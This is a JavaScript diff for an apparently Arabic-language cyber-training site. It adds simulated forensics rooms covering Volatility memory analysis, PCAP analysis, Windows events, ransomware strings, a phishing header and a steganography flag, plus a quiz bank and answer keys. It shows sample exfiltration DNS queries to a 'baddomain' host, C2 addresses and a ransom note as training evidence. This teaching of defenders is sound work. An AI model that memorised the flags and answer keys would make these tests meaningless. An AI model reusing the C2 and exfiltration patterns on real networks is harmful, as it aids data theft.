+function Hint(){const st=cfg.stateRef();st.h++;cfg.saveFn();Out("💡 "+(st.s<cfg.steps.length?hintLevel(cfg.steps[st.s].so,st.h):"اكتملت كل المراحل"),"in")}
+function Run(){const st=cfg.stateRef();const raw=$(cfg.cmdId).value.trim();if(!raw)return;$(cfg.cmdId).value="";recordHistory(cfg.cmdId,raw);Out(cfg.prompt+raw,"pr");
+const c=raw.toLowerCase().replace(/\s+/g," ");
+if(c=="clear"){$(cfg.termId).innerHTML="";return}
+if(c=="hint"){Hint();return}
+if(st.s>=cfg.steps.length){Out("اكتملت كل المراحل. لا توجد خطوات أخرى.","er");return}
+const stp=cfg.steps[st.s];
+if(stp.re.every(p=>new RegExp(p,"i").test(c))){Out(stp.out);if(stp.note)Out("📘 "+stp.note,"nt");st.s++;cfg.saveFn();Load()}
+else{st.w++;cfg.saveFn();Out("[محاكاة] الأمر لا يطابق هذه المرحلة. جرّب hint.","er");if(st.w%3==0)Out("🐧 يبدو أن الأمر يحتاج مراجعة — راجع أساسيات الطرفية في غرفة «تعلّم Linux» من صفحة الغرف.","nt")}}
+return{Out,Load,Run,Hint}
+}
+
+/* --- محرك عام 2: غرفة أدلة + أسئلة متسلسلة اختيار من متعدد --- */
+function evScore(st,ev){if(!st||!ev||st.i<ev.questions.length)return 0;let c=0;ev.questions.forEach((q,i)=>{if(st.ans[i]==q.c)c++});return Math.round(100*c/ev.questions.length)}
+function evRender(cid,ev,st,save,pfx){const total=ev.questions.length;
+let h="<div class='task'>"+ev.evidence+"</div>";
+if(st.i<total){const q=ev.questions[st.i];const picked=st.ans[st.i];
+h+="<div class='task' style='margin-top:10px;border-right-color:var(--bl)'><b>سؤال "+(st.i+1)+"/"+total+":</b> "+q.q+"</div><div style='margin-top:6px'>";
+q.opts.forEach((o,idx)=>{let cls="quizopt";if(picked!==undefined){if(idx==q.c)cls+=" right";else if(idx==picked)cls+=" wrong"}
+h+="<button class='"+cls+"' data-i='"+idx+"' "+(picked!==undefined?"disabled":"")+">"+o+"</button>"});
+h+="</div>";
+if(picked!==undefined){h+="<div class='d' style='margin-top:6px'>"+(picked==q.c?"✅ صحيح. ":"❌ غير دقيق. ")+q.ex+"</div>";
+h+="<button class='b' id='"+pfx+"next' style='margin-top:8px'>"+(st.i+1<total?"التالي ◀":"عرض النتيجة النهائية")+"</button>"}
+}else{const sc=evScore(st,ev);h+="<div class='task' style='border-right-color:var(--gr);margin-top:10px'><b>✅ انتهى التحقيق — النتيجة: "+sc+"/100</b></div>"+(ev.summary?"<div class='d' style='margin-top:6px'>"+ev.summary+"</div>":"")}
+$(cid).innerHTML=h;
+if(st.i<total){$(cid).querySelectorAll("button[data-i]").forEach(b=>{if(st.ans[st.i]===undefined)b.onclick=()=>{st.ans[st.i]=parseInt(b.dataset.i);save();evRender(cid,ev,st,save,pfx)}});
+const nb=document.getElementById(pfx+"next");if(nb)nb.onclick=()=>{st.i++;save();evRender(cid,ev,st,save,pfx)}}
+}
+function supEv(title,ev){return supWrap(title,ev.questions.map((q,i)=>supCard(i+1,q.q,"",q.opts[q.c],q.ex)))}
+
+/* ===== 1) تحليل الذاكرة (Memory Forensics) ===== */
+let fm={s:0,h:0,w:0,qa:{}};try{Object.assign(fm,JSON.parse(localStorage.getItem("kaliFM")||"{}"))}catch(e){}
+const fmsave=()=>{try{localStorage.setItem("kaliFM",JSON.stringify(fm))}catch(e){}};
+const FMQ=["ما الأسلوب الذي استخدمه المهاجم لإخفاء عمليته الخبيثة بين عمليات النظام؟",["تسمية العملية باسم يشبه عملية نظامية حقيقية (Masquerading)","تشفير القرص بالكامل","تعطيل جدار الحماية فقط"],0,"scvhost.exe يحاكي svchost.exe الحقيقي بحرف مقلوب — أسلوب تمويه (Masquerading) شائع جداً."];
+const FMSTEPS=[
+{ti:"عرض قائمة العمليات الجارية في الذاكرة",so:"pslist",re:["^pslist$"],out:"PID    PPID   Name\n612    512    explorer.exe\n2208   612    chrome.exe\n4521   3012   scvhost.exe   ⚠️\n5090   4521   cmd.exe",note:"PPID الخاص بـ scvhost.exe هو 3012 وليس 612 (explorer.exe) كالمعتاد لعمليات svchost الحقيقية — علاقة أصل/فرع غير طبيعية."},
+{ti:"فحص الاتصالات الشبكية النشطة",so:"netscan",re:["^netscan$"],out:"Proto  Local            Remote               State       PID\nTCP    10.0.0.15:51321  185.220.101.47:4444  ESTABLISHED 4521",note:"المنفذ 4444 منفذ افتراضي شهير لأدوات التحكم عن بعد مثل Metasploit Meterpreter."},
+{ti:"فحص الذاكرة بحثاً عن حقن أكواد داخل العملية المشبوهة",so:"malfind -p 4521",re:["malfind","4521"],out:"Process: scvhost.exe (Pid 4521)\nAddress: 0x7ff612340000  Protection: PAGE_EXECUTE_READWRITE\n4D 5A 90 00 03 00 00 00  MZ......  <- رأس ملف PE صالح داخل منطقة ذاكرة قابلة للتنفيذ",note:"وجود رأس MZ (بداية ملف PE) داخل منطقة ذاكرة RWX يؤكد حقن كود (Process Injection/Hollowing)."},
+{ti:"فحص مفتاح بدء التشغيل التلقائي للاستمرارية",so:'printkey -K "Software\\Microsoft\\Windows\\CurrentVersion\\Run"',re:["printkey","run"],out:"Registry: HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\nValue: SecurityHealth = C:\\Users\\Public\\scvhost.exe",note:"هذا ما يضمن للعملية الخبيثة العودة للعمل تلقائياً عند أي إعادة تشغيل (Persistence)."}
+];
+const fmEngine=mkLinearRoom({termId:"fmterm",cmdId:"fmcmd",tkId:"fmtk",repId:"fmrep",qzId:"fmqz",steps:FMSTEPS,stateRef:()=>fm,saveFn:fmsave,prompt:"volatility$ ",doneTitle:"تم تحديد العملية الخبيثة scvhost.exe ومسار استمرارها بالكامل!",doneBody:st=>"<b>الخلاصة:</b> عملية مموَّهة ← حقن كود (Process Hollowing) ← اتصال C2 على المنفذ 4444 ← استمرارية عبر مفتاح Run.<br><b>ATT&CK:</b> T1036 Masquerading ← T1055 Process Injection ← T1547.001 Registry Run Keys<br><b>النتيجة: "+Math.max(0,100-5*st.h-5*st.w)+"/100</b>",quizData:FMQ,quizKey:"fmq"});
+function fmLoad(){fmEngine.Load()}
+$("fmgo").onclick=()=>fmEngine.Run();$("fmcmd").addEventListener("keydown",e=>{if(e.key=="Enter")fmEngine.Run()});
+$("fmhb").onclick=()=>{$("fmcmd").focus();fmEngine.Hint()};
+$("fmcl").onclick=()=>{$("fmterm").innerHTML=""};
+
+/* ===== 2) تحليل حركة الشبكة PCAP (Network Forensics) ===== */
+let pc={s:0,h:0,w:0,qa:{}};try{Object.assign(pc,JSON.parse(localStorage.getItem("kaliPC")||"{}"))}catch(e){}
+const pcsave=()=>{try{localStorage.setItem("kaliPC",JSON.stringify(pc))}catch(e){}};
+const PCQ=["لماذا كانت طلبات DNS الطويلة وغير المعتادة في هذا الالتقاط مشبوهة؟",["DNS Tunneling يُستخدم لتهريب البيانات داخل استعلامات DNS العادية التي نادراً ما تُراقَب بدقة","لأن DNS يستخدم منفذاً غير قياسي","لأن حجم الحزمة كان صفراً"],0,"معظم الشبكات تسمح بمرور DNS دون فحص عميق، فيستغل المهاجمون ذلك لتهريب بيانات داخل أسماء نطاقات فرعية طويلة."];
+const PCSTEPS=[
+{ti:"عرض ملخص الاتصالات داخل ملف الالتقاط",so:"tcpdump -nr capture.pcap",re:["tcpdump","capture\\.pcap"],out:"10.0.0.15.51402 > 8.8.8.8.53: A4F2B91C7E.exfil-data.baddomain.com\n10.0.0.15.51500 > 185.220.101.47.443: TLS Handshake\n10.0.0.15.51502 > 185.220.101.47.443: Application Data (encrypted)",note:"اتصالان يستحقان الفحص: استعلام DNS غريب، واتصال HTTPS لعنوان خارجي نادر."},
+{ti:"تصفية طلبات DNS فقط",so:"tcpdump -nr capture.pcap port 53",re:["port 53"],out:"10.0.0.15 -> 8.8.8.8  DNS Query: A4F2B91C7E3D9F.exfil-data.baddomain.com\n10.0.0.15 -> 8.8.8.8  DNS Query: 9B1A0024FF88E1.exfil-data.baddomain.com",note:"النطاقات الفرعية الطويلة العشوائية نمط كلاسيكي لتسريب بيانات داخل DNS (DNS Tunneling/Exfiltration)."},
+{ti:"البحث عن نصوص HTTP واضحة داخل الملف",so:"strings capture.pcap | grep http",re:["strings","capture\\.pcap","grep","http"],out:"GET /beacon HTTP/1.1\nHost: 185.220.101.47\nUser-Agent: Mozilla/5.0 (compatible; C2Agent/1.0)",note:"User-Agent غير طبيعي وعنوان IP ثابت — مؤشر على قناة Command & Control نشطة."},
+{ti:"محاولة استخراج الملفات المنقولة من الالتقاط",so:"tcpflow -r capture.pcap",re:["tcpflow","capture\\.pcap"],out:"Extracted: 010.000.000.015.51600-185.220.101.047.00443.dat\n→ finance_Q3.xlsx.enc (2.4MB)",note:"اسم الملف المستخرج finance_Q3.xlsx.enc يؤكد تسريب بيانات مالية مشفّرة إلى الخارج."}
+];
+const pcEngine=mkLinearRoom({termId:"pcterm",cmdId:"pccmd",tkId:"pctk",repId:"pcrep",qzId:"pcqz",steps:PCSTEPS,stateRef:()=>pc,saveFn:pcsave,prompt:"analyst$ ",doneTitle:"تم كشف قناة C2 وتأكيد تسريب البيانات!",doneBody:st=>"<b>الخلاصة:</b> تهريب عبر DNS ← قناة C2 عبر HTTPS ← تسريب ملف مالي مشفّر.<br><b>ATT&CK:</b> T1071.004 DNS كقناة C2 ← T1048 Exfiltration Over Alternative Protocol<br><b>النتيجة: "+Math.max(0,100-5*st.h-5*st.w)+"/100</b>",quizData:PCQ,quizKey:"pcq"});
+function pcLoad(){pcEngine.Load()}
+$("pcgo").onclick=()=>pcEngine.Run();$("pccmd").addEventListener("keydown",e=>{if(e.key=="Enter")pcEngine.Run()});
+$("pchb").onclick=()=>{$("pccmd").focus();pcEngine.Hint()};
+$("pccl").onclick=()=>{$("pcterm").innerHTML=""};
+
+/* ===== 3) تحليل سجلات الويندوز المتقدم (Windows Event Forensics) ===== */
+let fw={i:0,ans:{}};try{Object.assign(fw,JSON.parse(localStorage.getItem("kaliFW")||"{}"))}catch(e){}
+const fwsave=()=>{try{localStorage.setItem("kaliFW",JSON.stringify(fw))}catch(e){}};
+const FWEV={evidence:"<pre dir='ltr' style='white-space:pre-wrap;margin:0'>Event ID 4624 (Logon) — 09:14:02\n  Account: jsmith | Logon Type: 3 (Network) | Source IP: 10.0.5.22\n\nEvent ID 4648 (Logon using explicit credentials) — 09:14:05\n  Account: jsmith | Target: admin_svc | Target Server: FILESRV01\n\nEvent ID 4688 (New Process Created) — 09:14:07\n  Parent: cmd.exe | New Process: psexec.exe | Host: FILESRV01</pre>",
+questions:[
+{q:"ما الذي يدل عليه الحدث 4648 (استخدام بيانات اعتماد صريحة) هنا؟",opts:["محاولة الوصول لجهاز بعيد (FILESRV01) باستخدام حساب آخر (admin_svc) — مؤشر حركة جانبية","المستخدم غيّر كلمة مروره","فشل تسجيل الدخول"],c:0,ex:"تسجيل الدخول بحساب غير الحساب الحالي للوصول لخادم آخر هو جوهر الحركة الجانبية (Lateral Movement)."},
+{q:"ما دلالة توقيت 4688 (تشغيل psexec.exe) بعد 4648 مباشرة بثانيتين فقط؟",opts:["العملية الجديدة شُغّلت على الخادم البعيد فور استخدام بيانات الاعتماد المسروقة — تسلسل متماسك لهجوم واحد","لا علاقة بين الحدثين إطلاقاً","4688 سبق 4648 زمنياً"],c:0,ex:"الترابط الزمني الدقيق بين الأحداث الثلاثة يحوّلها من سجلات منفصلة إلى دليل على هجوم واحد مترابط."},
+{q:"ما نوع الهجوم الأرجح الذي يصفه هذا التسلسل الكامل؟",opts:["حركة جانبية باستخدام بيانات اعتماد مسروقة عبر أدوات مثل PsExec (شبيه بـ Pass-the-Hash)","هجوم حرمان خدمة (DDoS)","هندسة اجتماعية عبر الهاتف"],c:0,ex:"تسلسل تسجيل دخول ← استخدام حساب آخر ← تشغيل أداة إدارة عن بعد هو النمط الكلاسيكي للحركة الجانبية داخل الدومين."}
+],summary:"<b>ATT&CK:</b> T1078 حساب صالح ← T1550.002 Pass-the-Hash ← T1021.002 SMB/Windows Admin Shares"};
+function fwLoad(){evRender("fwbox",FWEV,fw,fwsave,"fw")}
+
+/* ===== 4) تحليل برمجية خبيثة ساكن (Static Malware Analysis) ===== */
+let fmw={i:0,ans:{}};try{Object.assign(fmw,JSON.parse(localStorage.getItem("kaliFMW")||"{}"))}catch(e){}
+const fmwsave=()=>{try{localStorage.setItem("kaliFMW",JSON.stringify(fmw))}catch(e){}};
+const FMWEV={evidence:"<pre dir='ltr' style='white-space:pre-wrap;margin:0'>File: invoice_2024.exe (1.2MB)\nMD5: 9f3a1c2b7e5d4f6a8b0c1d2e3f4a5b6c\nVirusTotal: 42/70 engines → \"Ransom.LockBit\"\n\nExtracted strings:\n  \".locked\"\n  \"YOUR FILES ARE ENCRYPTED. Contact: pay-recover[.]biz\"\n  \"C2: 91.243.XX.XX:8080\"</pre>",
+questions:[
+{q:"بناءً على نتائج VirusTotal والنصوص المستخرجة، ما نوع هذه البرمجية؟",opts:["Ransomware (برمجية فدية)","متصفح إعلانات غير مؤذٍ","أداة نسخ احتياطي شرعية"],c:0,ex:"42 محرك فحص صنّفها Ransom.LockBit، والنصوص تحتوي رسالة فدية صريحة وامتداد .locked."},
+{q:"أي من هذه مؤشرات الاختراق (IOCs) الأنسب لحظره فوراً على جدار الحماية؟",opts:["امتداد الملف .locked فقط","نطاق/عنوان C2 المستخرج (pay-recover.biz و91.243.XX.XX)","اسم الملف invoice_2024.exe فقط"],c:1,ex:"اسم الملف والامتداد يسهل تغييرهما، أما عنوان C2 فهو مؤشر شبكي قابل للحظر الفعلي يمنع التواصل مع المهاجم."},
+{q:"ما أول إجراء احتوائي (Containment) يجب اتخاذه فور تأكيد إصابة جهاز بفدية؟",opts:["عزل الجهاز عن الشبكة فوراً لمنع الانتشار","إعادة تشغيل الجهاز وانتظار النتيجة","حذف الملف فقط وترك الجهاز متصلاً بالشبكة"],c:0,ex:"العزل الفوري يمنع الفدية من الانتشار لبقية الشبكة عبر مشاركات الملفات، وهو دائماً الخطوة الأولى."}
+],summary:"<b>ATT&CK:</b> T1486 Data Encrypted for Impact ← T1105 نقل الأدوات"};
+function fmwLoad(){evRender("fmwbox",FMWEV,fmw,fmwsave,"fmw")}
+
+/* ===== 5) تحليل رأس بريد تصيّدي (Email Header Forensics) ===== */
+let fem={i:0,ans:{}};try{Object.assign(fem,JSON.parse(localStorage.getItem("kaliFEM")||"{}"))}catch(e){}
+const femsave=()=>{try{localStorage.setItem("kaliFEM",JSON.stringify(fem))}catch(e){}};
+const FEMEV={evidence:"<pre dir='ltr' style='white-space:pre-wrap;margin:0'>From: IT Support &lt;support@paypal-secure-verify.com&gt;\nReturn-Path: &lt;bounce@mkt3.ru&gt;\nSubject: Urgent: Verify your account within 24 hours\nAuthentication-Results: spf=fail; dkim=fail; dmarc=fail\nReceived: from unknown (203.0.113.77) by mail.ru</pre>",
+questions:[
+{q:"ماذا يدل Authentication-Results: spf=fail; dkim=fail; dmarc=fail؟",opts:["الخادم المرسل غير مصرَّح له بالإرسال نيابة عن هذا النطاق — مؤشر انتحال قوي جداً","مشكلة اتصال بسيطة لا علاقة لها بالأمان","نجاح التحقق الكامل من الهوية"],c:0,ex:"فشل الثلاثة معاً (SPF وDKIM وDMARC) يعني عملياً أن الرسالة شبه مؤكدة الانتحال."},
+{q:"ما الدليل الإضافي الواضح على انتحال هوية PayPal هنا؟",opts:["نطاق المرسل paypal-secure-verify.com وليس paypal.com الرسمي، ويختلف تماماً عن Return-Path","توقيت إرسال الرسالة","طول عنوان الموضوع"],c:0,ex:"النطاق الحقيقي والمزيّف مختلفان تماماً، وRead-Path يشير لنطاق روسي (mkt3.ru) لا علاقة له بـ PayPal إطلاقاً."},
+{q:"ما الإجراء الصحيح تجاه هذا البريد؟",opts:["الإبلاغ عنه للأمن السيبراني وحذفه دون الضغط على أي رابط أو فتح مرفقات","الرد عليه لطلب تأكيد الهوية","تحويله لعشرة زملاء للتحقق من رأيهم"],c:0,ex:"القاعدة الذهبية: لا تتفاعل مع المحتوى المشبوه إطلاقاً، أبلغ فريق الأمن فوراً."}
+],summary:"<b>ATT&CK:</b> T1566.002 Spearphishing Link ← T1583.001 نطاق مُكتسب للانتحال"};
+function femLoad(){evRender("femwbox",FEMEV,fem,femsave,"fem")}
+
+/* ===== 6) سلسلة حفظ الأدلة (Chain of Custody) ===== */
+let coc={i:0,ans:{}};try{Object.assign(coc,JSON.parse(localStorage.getItem("kaliCOC")||"{}"))}catch(e){}
+const cocsave=()=>{try{localStorage.setItem("kaliCOC",JSON.stringify(coc))}catch(e){}};
+const COCEV={evidence:"<b>📜 أسئلة نظرية في إجراءات حفظ الأدلة الرقمية</b>",
+questions:[
+{q:"لماذا نعمل دائماً على نسخة طبق الأصل (Forensic Image) من القرص وليس القرص الأصلي؟",opts:["لحماية الدليل الأصلي من أي تغيير قد يُبطل قبوله قانونياً","لأن النسخ أسرع من التحليل المباشر","لتوفير مساحة التخزين فقط"],c:0,ex:"أي تعديل ولو بسيط على الدليل الأصلي (حتى مجرد فتح ملف) قد يُستخدم للطعن في صحته أمام القضاء."},
+{q:"ما وظيفة قيمة الهاش (Hash) التي تُحسب قبل وبعد تحليل نسخة الدليل؟",opts:["إثبات أن النسخة لم تتغيَّر إطلاقاً خلال التحليل (سلامة الدليل)","تشفير محتوى الملف","ضغط حجم البيانات"],c:0,ex:"تطابق الهاش قبل وبعد التحليل يثبت أن المحقق لم يُعدّل الدليل بأي شكل."},
+{q:"من يجب أن يكون له حق الوصول لسجل سلسلة حفظ الأدلة (Chain of Custody)؟",opts:["فقط الأشخاص المصرّح لهم رسمياً، مع توثيق كل عملية نقل أو وصول","أي موظف في الشركة دون قيود","لا داعي لتوثيقه إن كان فريق العمل صغيراً"],c:0,ex:"أي فجوة أو وصول غير موثّق في السلسلة قد يُستغل للطعن في سلامة الدليل بالكامل."},
+{q:"متى يبدأ توثيق سلسلة حفظ الأدلة؟",opts:["من لحظة جمع الدليل لأول مرة في موقع الحادثة","فقط بعد انتهاء التحقيق بالكامل","فقط إذا طلب القاضي ذلك لاحقاً"],c:0,ex:"أي فجوة زمنية في بداية التوثيق تُضعف قيمة الدليل القانونية بشكل كبير."}
+],summary:"هذه الإجراءات ليست بيروقراطية شكلية — هي ما يحدد هل يُقبل الدليل أمام القضاء أصلاً أم يُرفض بالكامل."};
+function cocLoad(){evRender("cocbox",COCEV,coc,cocsave,"coc")}
+
+/* ===== 7) كتابة تقرير حادثة (Incident Report) ===== */
+let rpt={i:0,ans:{}};try{Object.assign(rpt,JSON.parse(localStorage.getItem("kaliRPT")||"{}"))}catch(e){}
+const rptsave=()=>{try{localStorage.setItem("kaliRPT",JSON.stringify(rpt))}catch(e){}};
+const RPTEV={evidence:"<b>📋 ملخص الحادثة:</b> تم اختراق خادم ويب في منطقة DMZ عبر ثغرة تطبيقية، ثم استُخدمت بيانات اعتماد معاد استخدامها للوصول إلى الدومين الداخلي، وانتهى الأمر بسرقة بيانات من خادم الملفات.<br>اختر أدق صياغة لكل عنصر من عناصر تقرير الحادثة الرسمي:",
+questions:[
+{q:"ماذا حدث؟ (ملخص الحادثة)",opts:["اخترق مهاجم خادم ويب عام في DMZ، ثم تحرك جانبياً للدومين الداخلي وسرق بيانات من خادم الملفات","انقطع الإنترنت لبضع دقائق في الشركة","أحد الموظفين نسي كلمة مروره"],c:0,ex:"التقرير الجيد يذكر نقطة الدخول، مسار الهجوم، والنتيجة النهائية في جملة واحدة واضحة."},
+{q:"كيف حدث؟ (السبب الجذري - Root Cause)",opts:["ثغرة تطبيقية غير مرقّعة في الخادم العام، مع ضعف العزل الشبكي وتكرار بيانات الاعتماد بين الأنظمة","عطل كهربائي في مركز البيانات","المهاجم خمّن كلمة المرور عشوائياً من أول محاولة"],c:0,ex:"السبب الجذري يجب أن يحدد الثغرة التقنية والقصور الهيكلي الذي سمح بانتشار الهجوم، لا الحادثة نفسها فقط."},
+{q:"ما الأثر؟ (Impact)",opts:["سرقة بيانات حساسة من خادم الملفات الداخلي، مع احتمال وصول المهاجم لأنظمة إضافية عبر نفس بيانات الاعتماد","لا يوجد أي أثر يُذكر","توقف الطابعة عن العمل"],c:0,ex:"الأثر يجب أن يقيس الضرر الفعلي والمخاطر المستقبلية المرتبطة، لا أثراً عشوائياً لا علاقة له بالحادثة."},
+{q:"ما التوصية الوقائية الأهم؟",opts:["تحديث/ترقيع الخادم العام فوراً، عزل DMZ بشكل صارم عن الشبكة الداخلية، ومنع تكرار بيانات الاعتماد بين الأنظمة","شراء طابعة جديدة","تغيير شعار الشركة"],c:0,ex:"التوصية الجيدة تعالج السبب الجذري مباشرة، وليست إجراءً عاماً لا علاقة له بآلية الهجوم."}
+],summary:"هذا هو الشكل الذي يتوقعه أي مدير أو فريق قانوني من تقرير حادثة احترافي: ماذا، لماذا، ما الأثر، وما الحل — بدقة واختصار."};
+function rptLoad(){evRender("rptbox",RPTEV,rpt,rptsave,"rpt")}
+
+/* ===== 8) إخفاء المعلومات (Steganography) ===== */
+let steg={done:false,h:0};try{Object.assign(steg,JSON.parse(localStorage.getItem("kaliSteg")||"{}"))}catch(e){}
+const stegsave=()=>{try{localStorage.setItem("kaliSteg",JSON.stringify(steg))}catch(e){}};
+const STEG_B64="SGFja1RoZVBsYW5ldHt0aGVfbWV0YWRhdGFfbmV2ZXJfbGllc30=";
+const STEG_FLAG=atob(STEG_B64);
+function stegLoad(){$("stegmeta").textContent="File: suspicious_photo.jpg\nExifTool Version: 12.60\nImage Size: 1920x1080\nComment: "+STEG_B64+"\nSoftware: (none)\nGPS Data: (stripped)";
+$("stegrep").innerHTML=steg.done?("<div class='task' style='border-right-color:var(--gr)'><b>✅ تم الكشف!</b> الرسالة المخفية: "+STEG_FLAG+"<br><b>ATT&CK:</b> T1027.003 إخفاء البيانات داخل ملفات الصور (Steganography)</div>"):""}
+function stegCheck(){const v=$("stegans").value.trim();if(!v)return;
+if(v.toLowerCase()==STEG_FLAG.toLowerCase()){steg.done=true;stegsave();stegLoad();$("stegans").value=""}
+else{$("stegrep").innerHTML="<div class='task' style='border-right-color:var(--rd)'>❌ غير صحيح — تأكد أنك فككت ترميز Base64 بالكامل.</div>"}}
+$("steggo").onclick=stegCheck;$("stegans").addEventListener("keydown",e=>{if(e.key=="Enter")stegCheck()});
+$("steghb").onclick=()=>{steg.h++;stegsave();$("stegrep").innerHTML="<div class='task'>💡 "+(steg.h<=1?('جرّب: echo "'+STEG_B64+'" | base64 -d'):("الرسالة بعد الفك هي بالضبط: "+STEG_FLAG))+"</div>"};
+
+/* ===== ربط التبويبات الثمانية الجديدة ===== */
+$("tabFM").onclick=()=>{showView("fmView");$("tabFM").className="b on";fmLoad()};
+$("tabPC").onclick=()=>{showView("pcView");$("tabPC").className="b on";pcLoad()};
+$("tabFW").onclick=()=>{showView("fwView");$("tabFW").className="b on";fwLoad()};
+$("tabFMW").onclick=()=>{showView("fmwView");$("tabFMW").className="b on";fmwLoad()};
+$("tabFEM").onclick=()=>{showView("femView");$("tabFEM").className="b on";femLoad()};
+$("tabCOC").onclick=()=>{showView("cocView");$("tabCOC").className="b on";cocLoad()};
+$("tabRPT").onclick=()=>{showView("rptView");$("tabRPT").className="b on";rptLoad()};
+$("tabSTEG").onclick=()=>{showView("stegView");$("tabSTEG").className="b on";stegLoad()};
+["fmcmd","pccmd"].forEach(attachHistory);
+
+/* ===== لوحات المشرف للغرف الثمانية الجديدة ===== */
+supMount("fmView",()=>supSteps("تحليل الذاكرة — scvhost.exe",FMSTEPS));
+supMount("pcView",()=>supSteps("تحليل حركة الشبكة — DNS Tunneling + C2",PCSTEPS));
+supMount("fwView",()=>supEv("تحليل سجلات الويندوز المتقدم",FWEV));
+supMount("fmwView",()=>supEv("تحليل برمجية خبيثة ساكن",FMWEV));
+supMount("femView",()=>supEv("تحليل رأس بريد تصيّدي",FEMEV));
+supMount("cocView",()=>supEv("سلسلة حفظ الأدلة",COCEV));
+supMount("rptView",()=>supEv("كتابة تقرير حادثة",RPTEV));
+supMount("stegView",()=>supWrap("إخفاء المعلومات",[supCard(1,"فك ترميز Base64 من حقل Comment",'echo "'+STEG_B64+'" | base64 -d',STEG_FLAG,"حقل Comment في بيانات EXIF هو ترميز Base64 للرسالة المخفية.")]));
+
+/* ===== بنك الأسئلة الشامل (مسحوب تلقائياً من كل أقسام المنصة) ===== */
+function buildBank(){
+const bank=[];
+T.forEach(t=>{if(t.z)bank.push({q:t.z[0],opts:t.z[1],c:t.z[2],ex:"مهارة أداة: "+t.n,cat:"🛠 أدوات"})});
+[[MQ,"🔴 هجومي"],[CQ,"🔴 هجومي"],[PQ,"🔴 هجومي"],[VQ,"🔴 هجومي"],[CLQ,"🔴 هجومي"],[WLQ,"🔴 هجومي"],[WAQ,"🔴 هجومي"],[FMQ,"🔵 دفاعي"],[PCQ,"🔵 دفاعي"]].forEach(function(pair){const arr=pair[0],cat=pair[1];bank.push({q:arr[0],opts:arr[1],c:arr[2],ex:arr[3]||"",cat:cat})});
+EXP.forEach(sc=>{if(sc.q)bank.push({q:sc.q[0],opts:sc.q[1],c:sc.q[2],ex:"سيناريو: "+sc.title,cat:"🔴 هجومي"})});
+[[FWEV,"🔵 دفاعي"],[FMWEV,"🔵 دفاعي"],[FEMEV,"🔵 دفاعي"],[COCEV,"🔵 دفاعي"],[RPTEV,"🔵 دفاعي"]].forEach(function(pair){pair[0].questions.forEach(q=>bank.push({q:q.q,opts:q.opts,c:q.c,ex:q.ex,cat:pair[1]}))});
+return bank;
+}
+const BANK=buildBank();
+let qb={session:[],i:0,ans:{},best:0};try{Object.assign(qb,JSON.parse(localStorage.getItem("kaliQB")||"{}"))}catch(e){}
+const qbsave=()=>{try{localStorage.setItem("kaliQB",JSON.stringify(qb))}catch(e){}};
+function qbShuffle(arr){const a=arr.slice();for(let i=a.length-1;i>0;i--){const j=Math.floor(Math.random()*(i+1));const t=a[i];a[i]=a[j];a[j]=t}return a}
+function qbStart(){const cat=$("qbcat").value,cnt=parseInt($("qbcnt").value);
+const pool=BANK.filter(q=>cat=="all"||q.cat==cat);
+qb.session=qbShuffle(pool).slice(0,Math.min(cnt,pool.length));qb.i=0;qb.ans={};qbsave();qbLoad()}
+function qbLoad(){
+if(!qb.session.length){$("qbbox").innerHTML="<div class='task'>اختر التصنيف وعدد الأسئلة ثم اضغط «ابدأ اختبار جديد» — البنك يضم "+BANK.length+" سؤالاً من كل أقسام المنصة.</div>";return}
+const ev={evidence:"",questions:qb.session};
+evRender("qbbox",ev,qb,qbsave,"qb");
+if(qb.i>=qb.session.length){const sc=evScore(qb,ev);if(sc>qb.best){qb.best=sc;qbsave()}
+$("qbbox").insertAdjacentHTML("beforeend","<div class='d' style='margin-top:6px'>🏅 أفضل نتيجة لك حتى الآن: "+qb.best+"/100</div>")}
+}
+$("tabQB").onclick=()=>{showView("qbView");$("tabQB").className="b on";qbLoad()};
+$("qbgo").onclick=qbStart;
+supMount("qbView",()=>supWrap("بنك الأسئلة (عيّنة من الحل)",BANK.slice(0,15).map((q,i)=>supCard(i+1,q.q,"",q.opts[q.c],q.ex))));
+
+/* ===================== غرفة تعلّم Linux — طرفية حقيقية بنظام ملفات وهمي ===================== */
+function lxFreshFS(){return{type:"dir",perm:"drwxr-xr-x",owner:"root",children:{home:{type:"dir",perm:"drwxr-xr-x",owner:"root",children:{student:{type:"dir",perm:"drwxr-xr-x",owner:"student",children:{
+"documents":{type:"dir",perm:"drwxr-xr-x",owner:"student",children:{
+"notes.txt":{type:"file",perm:"-rw-r--r--",owner:"student",content:"اجتماع الفريق يوم الأحد الساعة 10 صباحاً."},
+"report.txt":{type:"file",perm:"-rw-r--r--",owner:"student",content:"تقرير الأداء الشهري - هذا الملف سري ولا يُشارك خارجياً."}
+}},
+"scripts":{type:"dir",perm:"drwxr-xr-x",owner:"student",children:{
+"backup.sh":{type:"file",perm:"-rw-r--r--",owner:"student",content:"#!/bin/bash\necho Backing up home directory..."}
+}},
+"old_logs":{type:"dir",perm:"drwxr-xr-x",owner:"student",children:{}},
+"logs":{type:"dir",perm:"drwxr-xr-x",owner:"student",children:{
+"auth.log":{type:"file",perm:"-rw-r--r--",owner:"student",content:"Jan 10 02:14:10 server sshd[1]: Failed password for invalid user admin from 203.0.113.5\nJan 10 02:14:12 server sshd[2]: Failed password for root from 203.0.113.5\nJan 10 02:14:15 server sshd[3]: Accepted password for student from 10.0.0.9\nJan 10 02:15:01 server sshd[4]: Failed password for invalid user admin from 203.0.113.5\nJan 10 02:15:03 server sshd[5]: Failed password for test from 203.0.113.5\nJan 10 03:00:00 server CRON[9]: session opened for user root"}
+}},
+"secret.txt":{type:"file",perm:"-rw-------",owner:"root",content:"flag{permissions_matter}"}
+}}}}}}}
+let LXFS=lxFreshFS();
+let lx={cwd:["home","student"],h:0,w:0,flags:{},qa:{},cmdCounts:{}};
+function lxFreshState(){return{cwd:["home","student"],h:0,w:0,flags:{},qa:{},cmdCounts:{}}}
+try{const sv=JSON.parse(localStorage.getItem("kaliLX")||"null");if(sv&&sv.fs&&sv.lx){LXFS=sv.fs;lx=sv.lx}}catch(e){}
+const lxsave=()=>{try{localStorage.setItem("kaliLX",JSON.stringify({fs:LXFS,lx:lx}))}catch(e){}};
+const LXTASKS=[
+{t:"انتقل إلى مجلد documents",c:()=>!!lx.flags.visitedDocuments,ex:"cd documents"},
+{t:"اعرض محتويات المجلد الحالي",c:()=>!!lx.flags.lsRan,ex:"ls -l"},
+{t:"ارجع إلى المجلد الرئيسي /home/student",c:()=>lx.flags.leftHome&&lx.cwd.join("/")=="home/student",ex:"cd ~"},
